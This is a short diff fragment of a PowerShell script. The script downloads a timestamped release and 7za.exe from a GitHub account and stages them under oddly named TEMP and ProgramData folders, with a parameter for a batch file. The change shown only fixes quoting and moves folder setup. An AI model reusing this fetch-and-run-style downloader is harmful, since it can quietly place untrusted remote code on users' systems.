@@ -8,7 +8,7 @@ Write-Host ""
 $DateVar = Get-Date -Format 'yyyyMMddHHmmss'
 $DownloadR = 'https://github.com/ClaususOrbis/haste/releases/download/waste/release?v=' + $DateVar
 $Download7z = 'https://claususorbis.github.io/haste/7za.exe'
-$Local7z = '$env:ProgramData\AMDI\7za.exe'
+$Local7z = "$env:ProgramData\AMDI\7za.exe"
 
 $TempPath = "$env:TEMP\SURNQQ"
 
@@ -17,16 +17,16 @@ $FilePath7z = "$TempPath\7za.exe"
 
 $cmd = if ($args.Count -gt 0) { $args[0] } else { $null }
 
+if (Test-Path -Path $TempPath) {
+	Remove-Item -Path $TempPath -Recurse -Force *>$null
+}
+New-Item -Path $TempPath -ItemType Directory *>$null
+
 function Invoke-DefaultProtocol {
     param(
         [string] $FilePathB,
 		[string] $FilePathBat
     )
-
-    if (Test-Path -Path $TempPath) {
-        Remove-Item -Path $TempPath -Recurse -Force *>$null
-    }
-    New-Item -Path $TempPath -ItemType Directory *>$null
 
     try {
         Invoke-WebRequest -Uri $DownloadR -UseBasicParsing -OutFile $FilePathR
